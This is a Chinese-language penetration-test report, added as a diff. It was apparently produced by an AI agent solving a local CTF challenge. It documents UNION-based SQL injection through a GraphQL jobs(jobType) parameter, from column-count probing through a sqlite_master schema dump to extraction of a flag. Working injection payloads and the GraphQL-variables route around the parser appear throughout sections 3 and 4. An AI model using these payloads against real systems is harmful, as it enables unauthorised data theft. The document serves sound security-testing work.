@@ -1,0 +1,253 @@
+# GraphQL 端点 SQL 注入渗透测试报告
+
+## 1. 任务概述
+
+### 1.1 测试目标
+
+- 目标地址：`http://127.0.0.1:32823/`
+- GraphQL 端点：`http://127.0.0.1:32823/graphql/`
+- 题目提示：A simple SQLi on one of the parameters of a GraphQL endpoint
+
+### 1.2 交付标准
+
+1. 确认 SQL 注入漏洞位置与利用方式
+2. 提取 flag 值
+3. 通过 cybersecurity-risk 工具落档漏洞记录
+
+### 1.3 执行计划
+
+任务分解为三个子任务：
+
+| 序号 | 子任务名称 | 目标 |
+|------|-----------|------|
+| 1-1 | 基线探测与 GraphQL 端点确认 | 确认端点可达性，通过 introspection 获取实际 Schema |
+| 1-2 | jobs(jobType) 参数 SQL 注入探测 | 定位注入点，确认注入类型与列数 |
+| 1-3 | SQLite 注入枚举表并提取 flag | 利用确认的注入点提取敏感数据 |
+
+---
+
+## 2. 子任务 1-1：基线探测与 GraphQL 端点确认
+
+### 2.1 执行过程
+
+向 `http://127.0.0.1:32823/graphql` 发送首次 POST 请求时，服务端返回 307 重定向至 `/graphql/`，重定向后请求体丢失导致 400 Bad Request。使用带尾部斜杠的路径 `/graphql/` 后请求正常。
+
+发送 introspection 查询：
+
+```json
+{"query":"{ __schema { queryType { fields { name args { name type { name kind ofType { name } } } } } mutationType { fields { name } } } }"}
+```
+
+响应（HTTP 200）：
+
+```json
+{"data":{"__schema":{"queryType":{"fields":[{"name":"jobs","args":[{"name":"jobType","type":{"name":null,"kind":"NON_NULL","ofType":{"name":"String"}}}]}]},"mutationType":null}}}
+```
+
+向 `users(id:1)` 发送查询返回 GraphQL 错误：
+
+```json
+{"data":null,"errors":[{"message":"Cannot query field 'users' on type 'Query'.","locations":[{"line":1,"column":3}]}]}
+```
+
+### 2.2 关键发现
+
+- 实际 Schema 与初始假设（基于页面 HTML 推测的 `users`/`login`）完全不同
+- Query 类型仅有 `jobs(jobType: String!)` 字段
+- 不存在 `users(id: ID)` 查询，不存在 `login` mutation（mutationType 为 null）
+- 服务端框架：uvicorn（Python）
+- 实际攻击面收敛为 `jobType` 参数
+
+### 2.3 工具调用统计
+
+共 4 次 do_http_request 调用，全部成功。
+
+---
+
+## 3. 子任务 1-2：jobs(jobType) 参数 SQL 注入探测
+
+### 3.1 基线响应
+
+正常查询 `jobType = "1"`：
+
+```json
+{"query":"query($t: String!) { jobs(jobType: $t) { __typename } }","variables":{"t":"1"}}
+```
+
+响应：`{"data":{"jobs":[]}}`（HTTP 200，空数组）
+
+### 3.2 单引号测试（GraphQL 字面量方式）
+
+直接在 query 字符串中嵌入单引号触发 GraphQL 解析器错误：
+
+```json
+{"data":null,"errors":[{"message":"unrecognized token: \"'1''\"","locations":[{"line":1,"column":3}],"path":["jobs"]}]}
+```
+
+该错误为 GraphQL 层词法分析报错，尚未证明 SQL 层可达。改用 `variables` 方式传递参数可绕过 GraphQL 解析器直接到达后端 SQL。
+
+### 3.3 联合注入列数探测
+
+通过 `variables` 传入 UNION payload，利用 SQLite 报错信息确定列数：
+
+| Payload | 响应 | 结论 |
+|---------|------|------|
+| `1' UNION SELECT NULL--` | "SELECTs to the left and right of UNION do not have the same number of result columns" | 列数不匹配 |
+| `1' UNION SELECT NULL, NULL--` | 同上 | 列数不匹配 |
+| `1' UNION SELECT NULL, NULL, NULL--` | 同上 | 列数不匹配 |
+| `1' UNION SELECT NULL, NULL, NULL, NULL--` | `{"data":{"jobs":[{"__typename":"Job"}]}}` | 4 列匹配，注入成功 |
+| `1' UNION SELECT NULL, NULL, NULL, NULL, NULL--` | "SELECTs to the left and right of UNION do not have the same number of result columns" | 列数过多 |
+
+### 3.4 回显列定位
+
+```json
+{"query":"query($t: String!) { jobs(jobType: $t) { id name type description } }","variables":{"t":"1' UNION SELECT 1,'C2','C3','C4'--"}}
+```
+
+响应：
+
+```json
+{"data":{"jobs":[{"id":1,"name":"C2","type":"C3","description":"C4"}]}}
+```
+
+全部 4 列均可回显数据。
+
+### 3.5 Job 类型字段结构（introspection）
+
+```json
+{"data":{"__type":{"name":"Job","fields":[{"name":"id","type":{"kind":"NON_NULL","ofType":{"name":"Int"}}},{"name":"name","type":{"kind":"NON_NULL","ofType":{"name":"String"}}},{"name":"type","type":{"kind":"NON_NULL","ofType":{"name":"String"}}},{"name":"description","type":{"kind":"NON_NULL","ofType":{"name":"String"}}}]}}}
+```
+
+### 3.6 数据库结构读取
+
+```json
+{"variables":{"t":"1' UNION SELECT 1,name,type,sql FROM sqlite_master WHERE type='table'--"}}
+```
+
+响应：
+
+```json
+{"data":{"jobs":[{"id":1,"name":"jobs","type":"table","description":"CREATE TABLE jobs (\n        id INTEGER PRIMARY KEY,\n        name TEXT,\n        type TEXT,\n        description TEXT\n    )"}]}}
+```
+
+确认：
+- 数据库类型：SQLite（从 UNION 列数报错信息判断）
+- 仅存在一张表：`jobs`
+- 表结构：`id INTEGER PRIMARY KEY, name TEXT, type TEXT, description TEXT`
+
+### 3.7 工具调用统计
+
+共 12 次 do_http_request 调用，全部成功。
+
+---
+
+## 4. 子任务 1-3：SQLite 注入枚举表并提取 flag
+
+### 4.1 表名枚举
+
+```json
+{"query":"query($t: String!) { jobs(jobType: $t) { id name type description } }","variables":{"t":"1' UNION SELECT 1,group_concat(name),3,4 FROM sqlite_master WHERE type='table'--"}}
+```
+
+响应：`{"data":{"jobs":[{"id":1,"name":"jobs","type":"3","description":"4"}]}}`
+
+确认数据库仅含 `jobs` 一张表。
+
+### 4.2 全量建表语句枚举
+
+```json
+{"variables":{"t":"1' UNION SELECT 1,group_concat(sql),3,4 FROM sqlite_master--"}}
+```
+
+响应仅返回 jobs 表定义，无其他表。
+
+### 4.3 Flag 提取
+
+```json
+{"query":"query($t: String!) { jobs(jobType: $t) { id name type description } }","variables":{"t":"1' UNION SELECT id,name,type,description FROM jobs--"}}
+```
+
+响应：
+
+```json
+{"data":{"jobs":[
+  {"id":1,"name":"Senior Frontend Dev","type":"front-end","description":"reactjs"},
+  {"id":2,"name":"Staff Backend Python","type":"back-end","description":"django"},
+  {"id":3,"name":"Hidden job","type":"private","description":"flag{3c8f1e0c-ed42-4e5f-a038-61d9c40b9fc9}"},
+  {"id":4,"name":"Frontend Dev","type":"front-end","description":"angular"}
+]}}
+```
+
+### 4.4 提取结果
+
+**Flag 值**：`flag{3c8f1e0c-ed42-4e5f-a038-61d9c40b9fc9}`
+
+存储位置：`jobs` 表 id=3 行，name="Hidden job"，type="private"，description 字段。
+
+### 4.5 工具调用统计
+
+共 4 次工具调用（3 次 do_http_request + 1 次 cybersecurity-risk），全部成功。
+
+---
+
+## 5. 漏洞记录
+
+已通过 cybersecurity-risk 工具落档：
+
+| 字段 | 值 |
+|------|-----|
+| target | http://127.0.0.1:32823/graphql/ |
+| title | GraphQL jobs(jobType) 参数存在 UNION SQL 注入 |
+| type | sqli |
+| severity | high |
+| parameter | jobType (variables.t) |
+| payload | `1' UNION SELECT id,name,type,description FROM jobs--` |
+| request-file | /home/djx/yakit-projects/temp/http-request-2382808358.txt |
+| response-file | /home/djx/yakit-projects/temp/http-response-1584796142.txt |
+
+---
+
+## 6. 结论
+
+### 6.1 漏洞摘要
+
+GraphQL 端点 `http://127.0.0.1:32823/graphql/` 的 `jobs` 查询中 `jobType: String!` 参数存在 SQL 注入漏洞。后端将 `jobType` 值直接拼接进 SQLite SELECT 语句的 WHERE 子句，未使用参数化查询。攻击者可通过 UNION SELECT 注入读取数据库全部数据。
+
+### 6.2 技术细节
+
+- 注入类型：UNION 联合查询注入
+- 数据库类型：SQLite
+- 列数：4
+- 注入方式：通过 GraphQL variables 传递（绕过 GraphQL 解析器的字符串转义）
+- 回显通路：全部 4 列均映射到 GraphQL 响应字段（id/name/type/description）
+
+### 6.3 交付物清单
+
+| 交付项 | 状态 |
+|--------|------|
+| SQL 注入漏洞确认 | 已完成 |
+| 可复现 PoC 请求 | 已完成（见第 4.3 节） |
+| Flag 提取 | `flag{3c8f1e0c-ed42-4e5f-a038-61d9c40b9fc9}` |
+| cybersecurity-risk 落档 | 已完成（severity=high） |
+
+### 6.4 执行效率
+
+| 指标 | 数值 |
+|------|------|
+| 总工具调用次数 | 20 次 |
+| 成功率 | 100%（无失败调用） |
+| 总执行时间 | 约 10 分钟 |
+| 子任务数 | 3 个（全部完成） |
+
+---
+
+## 7. 附录：参考文件索引
+
+| 文件 | 路径 |
+|------|------|
+| 子任务 1-1 结果摘要 | /home/djx/yakit-projects/aispace/5886_session_20261209_699db/task_1-1_baseline_recon/task_1_1_baseline_recon_result_summary.txt |
+| 子任务 1-2 结果摘要 | /home/djx/yakit-projects/aispace/5886_session_20261209_699db/task_1-2_jobsjobtype参数sql注入探测/task_1_2_jobsjobtype参数sql注入探测_result_summary.txt |
+| 子任务 1-3 结果摘要 | /home/djx/yakit-projects/aispace/5886_session_20261209_699db/task_1-3_利用确认注入点提取flag/task_1_3_利用确认注入点提取flag_result_summary.txt |
+| 漏洞 PoC 请求文件 | /home/djx/yakit-projects/temp/http-request-2382808358.txt |
+| 漏洞 PoC 响应文件 | /home/djx/yakit-projects/temp/http-response-1584796142.txt |
+| Flag 提取响应文件 | /home/djx/yakit-projects/temp/http-response-1584796142.txt |
